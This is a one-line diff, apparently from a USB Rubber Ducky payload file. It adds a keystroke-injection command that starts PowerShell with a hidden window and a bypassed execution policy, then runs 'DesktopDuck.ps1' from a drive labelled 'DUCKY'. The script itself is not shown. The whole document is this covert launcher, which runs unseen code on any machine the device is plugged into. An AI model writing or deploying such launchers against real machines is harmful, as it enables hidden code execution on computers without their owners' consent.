@@ -1,0 +1,1 @@
+STRING powershell -Noni -NoP -W h -EP Bypass iex((Get-Volume -FileSystemLabel 'DUCKY').DriveLetter+':\DesktopDuck.ps1')
